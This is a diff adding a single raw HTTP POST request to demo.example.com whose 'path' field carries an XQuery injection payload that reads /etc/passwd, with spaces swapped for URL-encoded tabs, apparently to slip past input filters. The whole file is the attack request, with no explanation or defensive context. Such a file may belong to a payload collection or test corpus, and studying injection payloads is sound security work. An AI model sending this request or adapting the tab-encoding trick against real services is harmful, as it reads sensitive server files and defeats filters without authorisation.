@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 53
+Connection: close
+
+path=for%09$u%09in%09doc('/etc/passwd')%09return%09$u
